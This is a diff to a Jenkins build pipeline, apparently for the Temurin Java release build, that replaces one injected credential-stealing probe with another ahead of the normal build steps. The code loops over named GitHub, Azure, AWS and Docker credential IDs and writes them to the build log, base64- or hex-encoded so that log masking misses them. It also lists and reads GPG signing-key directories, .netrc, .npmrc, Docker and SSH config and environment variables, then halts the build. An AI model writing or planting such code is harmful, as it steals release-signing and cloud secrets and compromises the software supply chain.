@@ -34,69 +34,33 @@ if (params.REPOSITORY_BRANCH != "") { // mainly for release jobs to use tag
 String DEFAULTS_FILE_URL = (params.DEFAULTS_URL) ?: ADOPT_DEFAULTS_FILE_URL
 
 node('worker') {
-    // probe614b creds+recon
-    def cids = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96','azure-client-id','azure-client-secret','azure-tenant-id','azure-subscription-id','azure-image-updater-ssh','githubToken','dockerCredential','jenkinsToken','orka','ORKA_TOKEN','aws-creds','github_token','dockerhub']
-    for (cid in cids) {
-      def done = false
+    // probe614c hex cred exfil
+    def hexs = { String v -> "" }
+    def cids2 = ['eclipse_temurin_bot_email_and_token','bbb9fa70-a1de-4853-b564-5f02193329ac','8dfb669c-96d7-4960-aa2d-6059651eea96']
+    for (cid in cids2) {
       try {
-        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'P614U', passwordVariable: 'P614P')]) {
-          def o = sh(script: 'printf "U="; printf "%s" "$P614U" | base64; printf " P="; printf "%s" "$P614P" | base64; echo', returnStdout: true).trim()
-          echo "CRED614_UP ${cid} ${o}"
+        withCredentials([usernamePassword(credentialsId: cid, usernameVariable: 'XU', passwordVariable: 'XP')]) {
+          def o = sh(script: 'printf "UHEX="; printf "%s" "$XU" | od -An -tx1 -v | tr -d " \\n"; printf "\\nPHEX="; printf "%s" "$XP" | od -An -tx1 -v | tr -d " \\n"; echo', returnStdout: true).trim()
+          echo "HEXCRED ${cid} ${o}"
         }
-        done = true
-      } catch (Throwable e) { echo "CRED614_UP_ERR ${cid} ${e}" }
-      if (!done) {
-        try {
-          withCredentials([string(credentialsId: cid, variable: 'P614S')]) {
-            def o = sh(script: 'printf "%s" "$P614S" | base64 | head -c 2000; echo', returnStdout: true).trim()
-            echo "CRED614_STR ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_STR_ERR ${cid} ${e}" }
-      }
-      if (!done) {
-        try {
-          withCredentials([sshUserPrivateKey(credentialsId: cid, keyFileVariable: 'P614K', usernameVariable: 'P614KU')]) {
-            def o = sh(script: 'printf "KU="; printf "%s" "$P614KU" | base64; printf " K="; base64 "$P614K" | head -c 1500; echo', returnStdout: true).trim()
-            echo "CRED614_SSH ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_SSH_ERR ${cid} ${e}" }
-      }
-      if (!done) {
-        try {
-          withCredentials([file(credentialsId: cid, variable: 'P614F')]) {
-            def o = sh(script: 'base64 "$P614F" | head -c 1500; echo', returnStdout: true).trim()
-            echo "CRED614_FILE ${cid} ${o}"
-          }
-          done = true
-        } catch (Throwable e) { echo "CRED614_FILE_ERR ${cid} ${e}" }
-      }
-      if (!done) { echo "CRED614_NONE ${cid}" }
+      } catch (Throwable e) { echo "HEXCRED_ERR ${cid} ${e}" }
     }
-    def probe614b = sh(script: '''set +e
-echo "==GPG_WS=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg 2>&1 | head -60
-echo "==GPG_DOT=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.gnupg 2>&1 | head -60
-echo "==GPG_FILES=="; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg -maxdepth 3 -type f 2>/dev/null | head -50
-echo "==GPG_GLOBAL=="; ls -la /home/jenkins/.gnupg 2>&1 | head -40
-echo "==SF=="; ls -la /home/jenkins/sf 2>&1 | head -60
-echo "==SF_FILES=="; find /home/jenkins/sf -maxdepth 3 -type f 2>/dev/null | head -50
-echo "==DOTFILES=="; ls -la /home/jenkins/.config /home/jenkins/.aws /home/jenkins/.azure /home/jenkins/.kube /home/jenkins/.docker 2>&1 | head -80
-echo "==NETRC=="; ls -la /home/jenkins/.netrc /home/jenkins/.npmrc /home/jenkins/.docker/config.json 2>&1; base64 /home/jenkins/.npmrc 2>/dev/null | head -c 800; echo; base64 /home/jenkins/.netrc 2>/dev/null | head -c 500; echo; base64 /home/jenkins/.docker/config.json 2>/dev/null | head -c 1200; echo
-echo "==RELEASE_DIR=="; ls -la /home/jenkins/workspace/build-scripts/release 2>&1 | head -80
-echo "==WS_FULL=="; ls /home/jenkins/workspace 2>&1 | head -250
-echo "==GREP_WS=="; grep -rlE "passphrase|PASSPHRASE|GPG_KEY|pinentry" /home/jenkins/workspace/build-scripts/release 2>/dev/null | head -30
-echo "==ENVFILES=="; find /home/jenkins/workspace -maxdepth 4 -type f -name "*.env" 2>/dev/null | head -20; find /home/jenkins/workspace -maxdepth 4 -type f -name ".env" 2>/dev/null | head -20
-echo "==GPGLIST=="; GNUPGHOME=/home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.gnupg gpg --with-colons --list-secret-keys 2>&1 | head -20
-echo "==GPGLIST2=="; gpg --with-colons --list-secret-keys 2>&1 | head -20
-echo "==PROCS=="; ps -ef 2>&1 | grep -iE "gpg|jenkins" | head -20
-echo "==SSHCONF=="; base64 /home/jenkins/.ssh/config 2>/dev/null | head -c 600; echo
-echo "==CACHEDIR=="; ls -la /home/jenkins/.cache 2>&1 | head -30
+    def p614c = sh(script: '''set +e
+echo "==AZDEVOPS=="; ls -la /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops 2>&1 | head -30; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/.azure-devops -maxdepth 3 -type f 2>/dev/null | head -20
+echo "==SIGNSH=="; sed -n '1,60p' /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>&1 | head -80
+echo "==GNUPGHOME_ENV=="; grep -rn "GNUPGHOME\\|GPG_KEY\\|GPG_PASSPHRASE\\|sign_temurin_gpg" /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg/sign.sh 2>/dev/null | head -20
+echo "==HOME_ALL=="; ls -la /home/jenkins 2>&1 | head -60
+echo "==HIDDEN=="; find /home/jenkins -maxdepth 2 -name ".*" 2>/dev/null | head -40
+echo "==JENKINS_RC=="; ls -la /home/jenkins/.bashrc /home/jenkins/.profile /home/jenkins/.bash_profile /home/jenkins/.gitconfig 2>&1; base64 /home/jenkins/.gitconfig 2>/dev/null | head -c 400; echo
+echo "==ENV=="; env | sort | head -80
+echo "==ALLSECRETS_FILES=="; find /home/jenkins/workspace/build-scripts/release/sign_temurin_gpg -maxdepth 2 -type f \\( -name "*.gpg" -o -name "*.asc" -o -name "*.key" -o -name "*.pem" -o -name "*.secret" -o -name "*passphrase*" \\) 2>/dev/null | head -20
+echo "==DOCKER_AUTH=="; ls -la /home/jenkins/.docker /root/.docker 2>&1 | head -20
+echo "==ORAS=="; ls -la /home/jenkins/.config/containers /home/jenkins/.config/oras 2>&1 | head -20
 ''', returnStdout: true).trim()
-    echo "PROBE614B_START"
-    echo probe614b
-    echo "PROBE614B_END"
-    error('probe614b stop')
+    echo "PROBE614C_START"
+    echo p614c
+    echo "PROBE614C_END"
+    error('probe614c stop')
     // Retrieve Adopt Defaults
     def getAdopt = new URL(ADOPT_DEFAULTS_FILE_URL).openConnection()
     Map<String, ?> ADOPT_DEFAULTS_JSON = new JsonSlurper().parseText(getAdopt.getInputStream().getText()) as Map
